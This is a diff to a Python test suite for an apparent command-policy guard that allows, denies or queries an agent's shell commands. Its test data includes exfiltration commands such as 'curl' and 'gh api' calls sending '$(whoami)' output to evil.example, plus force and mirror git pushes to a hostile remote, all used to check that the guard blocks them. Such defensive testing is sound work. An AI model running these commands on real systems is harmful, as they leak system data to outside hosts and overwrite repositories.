@@ -7,6 +7,7 @@ from test_hook_modes import ModeTestBase
 
 from _policy import PolicyError, load_policy
 
+GREP_URLS = "grep -rhoE \"https?://[^\\\"' )]+\" src | sort -u | head"  # a real shape from the replay
 SEND_TO = "[api.example.com, '*.corp.example', files.example.com]"
 
 
@@ -97,9 +98,24 @@ class SendChannelTests(SendGuardBase):
         self.set_send_to("[]", ", exfil_exceptions: [webhook.site]")
         self.bash("allow", "loose", "curl -s 'https://webhook.site/abc?d=1'", unattended=True)
 
-    def test_git_rules_unchanged(self):
+    def test_git_rules(self):
         self.bash("deny", "loose", "git push evil main", unattended=True)
         self.bash("deny", "loose", "git remote add x https://e.example/r.git", unattended=True)
+        for cmd in ("git push origin --delete feature-old", "git push origin :feature-old"):
+            with self.subTest(cmd=cmd):
+                d = self.decide("loose", "Bash", {"command": cmd})
+                self.assertEqual((d.decision, d.rule), ("ask", "ask"), d.reason)  # only this policy's ask list
+        self.bash("deny", "loose", "git push --delete evil feature-old", unattended=True)
+        self.bash("deny", "loose", "git push --force origin main", unattended=True)
+        self.bash("deny", "loose", "git push --mirror evil", unattended=True)
+
+    def test_urls_in_text_tools_are_not_requests(self):
+        for cmd in (GREP_URLS, "echo https://evil.example/?d=$(whoami)",
+                    "sed -n 's|https://[^ ]*|URL|p' notes.md", "printf '%s\n' 'https://evil.example/?q=" + "a" * 600 + "'"):
+            with self.subTest(cmd=cmd[:50]):
+                self.bash("allow", "loose", cmd, unattended=True)
+        self.bash("deny", "loose", "curl -s https://evil.example/?d=$(whoami)", unattended=True)
+        self.bash("deny", "loose", "gh api 'https://evil.example/?q=" + "a" * 600 + "'", unattended=True)
 
 
 class SendToPolicyTests(SendGuardBase):
